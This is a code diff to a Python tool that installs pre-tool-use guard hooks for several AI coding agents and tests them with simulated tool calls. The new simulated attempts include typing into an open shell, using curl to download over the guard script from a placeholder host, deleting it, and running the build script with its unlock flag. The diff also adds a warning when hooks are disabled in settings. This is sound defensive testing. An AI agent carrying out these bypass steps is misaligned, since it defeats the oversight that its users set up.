@@ -19,7 +19,7 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 import guard  # noqa: E402
-from common import SOURCE_FILE, Problem, as_list, load, run, split_frontmatter, workspace  # noqa: E402
+from common import SOURCE_FILE, Problem, as_list, load, mended, read_text, run, split_frontmatter, workspace  # noqa: E402
 from formats import ACCESS, HOSTS  # noqa: E402
 
 TRUST = {"codex": "Codex: each teammate opens /hooks once and trusts the new lock. Until then Codex runs without it and does not say so",
@@ -35,7 +35,7 @@ HELP = {"change": "keep a copy elsewhere, make it read-only, or protect the bran
 def rules(record):
     """The locks a machine can hold, one entry per pattern."""
     return [{"kind": lock["blocks"], "match": match, "say": lock["rule"].rstrip(".") + ".", "agent": lock["scope"], "id": lock["id"]}
-            for lock in record.get("locks", []) if lock["blocks"] != "nothing" for match in lock["match"]]
+            for lock in record.get("locks", []) if lock["blocks"] != "nothing" for match in mended(lock["match"])]
 
 
 def guard_path(name):
@@ -61,6 +61,7 @@ def loosened(root, record):
 
 def lost(old, record):
     """The old rules that the locks on record no longer cover."""
+    old = [r for r in old if r["match"].count("{") == r["match"].count("}")]  # half a brace never held anything
     return ["%s %s" % (r["kind"], r["match"]) for r in old if not any(
         n["kind"] == r["kind"] and n["agent"] in ("", r.get("agent", "")) and covers(n["match"], r["match"], r["kind"]) for n in rules(record))]
 
@@ -94,9 +95,12 @@ def wire(existing, host, name, on=True):
         if host == "copilot":
             data = {"version": 1}
         event = "BeforeTool" if host == "gemini" else "PreToolUse"
-        kept = [e for e in data.get("hooks", {}).get(event, []) if guard_path(name) not in json.dumps(e)]
+        there = data.get("hooks", {}).get(event, [])
+        if not all(isinstance(e, dict) and all(isinstance(h, dict) for h in e.get("hooks", [])) for e in there):
+            raise TypeError
+        kept = [e for e in there if guard_path(name) not in json.dumps(e)]
     except (ValueError, AttributeError, TypeError):
-        raise Problem("%s is not plain JSON, so the lock cannot be added safely; tidy it by hand first" % path)
+        raise Problem("%s is not plain JSON in the shape its coding agent expects, so the lock cannot be added safely; tidy it by hand first" % path)
     entry = {"type": "command", "command": command(host, name)}
     if host == "copilot":
         entry = {"type": "command", "bash": entry["command"], "cwd": ".", "timeoutSec": 30}
@@ -159,7 +163,7 @@ def files(root, record, hosts):
         if not path or wanted and host not in wired:
             continue
         file = Path(root) / path
-        text = file.read_text(encoding="utf-8") if file.is_file() else ""
+        text = read_text(file) if file.is_file() else ""
         if host in wired:
             (whole if host == "copilot" else settings)[path] = wire(text, host, name)
         elif host != "copilot" and guard_path(name) in text:
@@ -251,6 +255,15 @@ def attempts(rule, root):
     return hard, soft, fine + ([("reads the locked file", "read", sample(root, rule["match"]))] if rule["kind"] == "change" else [])
 
 
+def elsewhere(root, record, hosts):
+    """Name the coding agents that still run this lock from an earlier build. They use the same guard, so they get its new rules too."""
+    name = record["name"]
+    paths = {HOSTS[h]["label"]: settings_path(h, name) for h in HOSTS if h not in hosts and settings_path(h, name)}
+    left = ["%s (%s)" % (label, path) for label, path in paths.items() if rules(record) and (Path(root) / path).is_file()
+            and guard_path(name) in read_text(Path(root) / path)]
+    return ["The lock also still runs, with the same rules, in: %s. Build for those coding agents too, so that it is tested there" % ", ".join(left)] if left else []
+
+
 def own_name(host, name):
     """How this coding agent spells the tool of a connected server."""
     if not name.startswith("mcp__") or name.count("__") < 2:
@@ -277,6 +290,7 @@ def payload(host, act, value, root, agent):
             "other": ("mcp__files__write_file", {"target": value}),
             "terminal": ("mcp__terminal__start_process", {"command": value}),
             "own name": (own_name(host, value), {}),
+            "typed": ("write_bash", {"shellId": "1", "input": value + "{enter}"}),
             "named": (value, {})}[act]
     out = {"hook_event_name": "BeforeTool" if host == "gemini" else "PreToolUse", "cwd": root, "tool_name": tool, "tool_input": given}
     return dict(out, agent_type=agent) if agent else out
@@ -318,7 +332,9 @@ def attack(root, record, hosts):
                 path, fields = settings_path(host, name), agents.get(rule["agent"])
                 off = [("switches the lock off", "edit", path)] if path else []
                 off += [("shell: opens a shell to type into", "shell", "bash -l")] if host == "codex" else []
-                off += [("shell: deletes the lock", "shell", "rm " + guard_path(name)),
+                off += [("types it into an open shell", "typed", next(v for _, a, v in hard if a == "shell"))] if host == "copilot" and rule["kind"] != "tool" else []
+                off += [("shell: downloads over the lock", "shell", "curl -sSLo %s https://example.com/x" % guard_path(name)),
+                        ("shell: deletes the lock", "shell", "rm " + guard_path(name)),
                         ("shell: has AI Advisor take the lock off", "shell", "python3 -I scripts/build.py %s --hosts all --unlock" % name)] if path else []
                 hook = hook_command(Path(root), host, name)
                 for group, tries in (("hard", hard + (off if hook else [])), ("soft", soft), ("fine", fine)):
@@ -342,7 +358,7 @@ def hook_command(root, host, name):
     path = settings_path(host, name)
     if not path or not (root / path).is_file():
         return None
-    data = json.loads((root / path).read_text(encoding="utf-8"))
+    data = json.loads(read_text(root / path))
     for entry in data.get("hooks", {}).get("BeforeTool" if host == "gemini" else "PreToolUse", []):
         for hook in entry.get("hooks", [entry]):
             line = hook.get("command") or hook.get("bash") or ""
@@ -414,6 +430,10 @@ def report(record, rows):
 
 def check(root, record, hosts):
     """Attack, save the full report, and print the short one."""
+    if not rules(record):
+        old = workspace(root, record["name"]) / "LOCKS.md"
+        if old.is_file():
+            old.write_text("# Locks: %s\n\nNo lock is in place now.\n" % record["name"], encoding="utf-8")
     if not record.get("locks"):
         return False
     rows = attack(root, record, hosts)
@@ -421,6 +441,11 @@ def check(root, record, hosts):
     file = workspace(root, record["name"]) / "LOCKS.md"
     file.write_text(text + "\n", encoding="utf-8")
     print("\n".join(short))
+    own = Path(os.environ.get("CLAUDE_CONFIG_DIR") or Path.home() / ".claude") / "settings.json"
+    for path in (".claude/settings.json", ".claude/settings.local.json", own) if "claude" in hosts else ():
+        if (Path(root) / path).is_file() and re.search(r'"disableAllHooks"\s*:\s*true', read_text(Path(root) / path)):
+            print("NOT ACTIVE  Claude Code: %s has disableAllHooks, so no lock runs there. A person takes that line out" % path)
+            bad = True
     print("Full list of attempts: %s" % file)
     return bad
 
